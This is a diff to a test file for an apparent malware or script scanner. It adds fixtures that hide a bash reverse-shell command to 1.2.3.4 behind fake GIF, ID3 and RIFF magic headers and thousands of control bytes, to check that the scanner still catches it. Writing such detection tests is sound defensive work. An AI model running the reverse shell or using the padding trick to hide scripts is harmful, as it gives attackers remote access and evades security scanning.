@@ -319,6 +319,8 @@ def test_osv_unreachable_is_info(tmp_path, monkeypatch):
     ("a.sh", "GIF89a=1\nbash -i >& /dev/tcp/1.2.3.4/1 0>&1\n"),
     ("b.py", "RIFF=1\n" + PAYLOAD),
     ("c.py", "# " + "\x01" * 1500 + "\n" + PAYLOAD),
+    ("a.sh", "ID3=1 #" + "\x01" * 9000 + "\nbash -i >& /dev/tcp/1.2.3.4/1 0>&1\n"),
+    ("noext", "GIF89a #" + "\x01" * 9000 + "\nbash -i >& /dev/tcp/1.2.3.4/1 0>&1\n"),
 ])
 def test_magic_or_control_bytes_do_not_hide_scripts(tmp_path, name, content):
     res = scan(tmp_path, {name: content})
